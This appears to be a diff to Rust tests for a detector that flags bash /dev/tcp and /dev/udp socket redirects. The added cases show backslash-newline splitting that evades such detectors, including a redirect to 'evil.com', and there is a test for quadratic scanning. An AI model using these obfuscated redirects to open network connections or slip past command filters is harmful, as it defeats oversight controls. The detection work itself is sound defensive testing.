@@ -23,6 +23,15 @@ fn socket_lines_match() {
         "cat f > /dev/t*/h/80",
         "cat f > /dev/{tcp,udp}/h/80",
         "cat <<EOF\nexec 3<>/dev/tcp/h/80\nEOF",
+        // Backslash-newline is removed before bash splits words.
+        "cat </dev/t\\\ncp/127.0.0.1/80",
+        "cat </dev/\\\ntcp/127.0.0.1/80",
+        "cat < /de\\\nv/tcp/h/80",
+        "exec 3<>/dev/t\\\ncp/evil.com/443",
+        "echo hi >/dev/u\\\ndp/1.2.3.4/53",
+        "cat </\\\ndev/tcp/h/80",
+        "cat f > /dev/t\\\ncp/$h/80",
+        "cat <\\\n/dev/tcp/127.0.0.1/80",
         // Not a redirect. One ask, never a lower tier (§4.7).
         "grep -c /dev/tcp/ notes.md",
     ] {
@@ -60,5 +69,16 @@ fn the_documented_gaps_are_still_gaps() {
         "python3 -c 'import socket; socket.create_connection((\"h\", 80))'",
     ] {
         assert!(!opens_raw_socket(cmd), "now matched, update the doc: {cmd}");
+    }
+}
+
+/// A run of operators is one redirection, read once. Reading a target from
+/// every character of the run made the scan quadratic in the run's length.
+#[test]
+fn an_operator_run_yields_one_target() {
+    const RUN: usize = 4096;
+    for op in [">", "<>", ">&"] {
+        let cmd = format!("echo hi {}/dev/tcp/h/80", op.repeat(RUN));
+        assert_eq!(redirect_targets(&cmd), vec!["/dev/tcp/h/80"], "op: {op}");
     }
 }
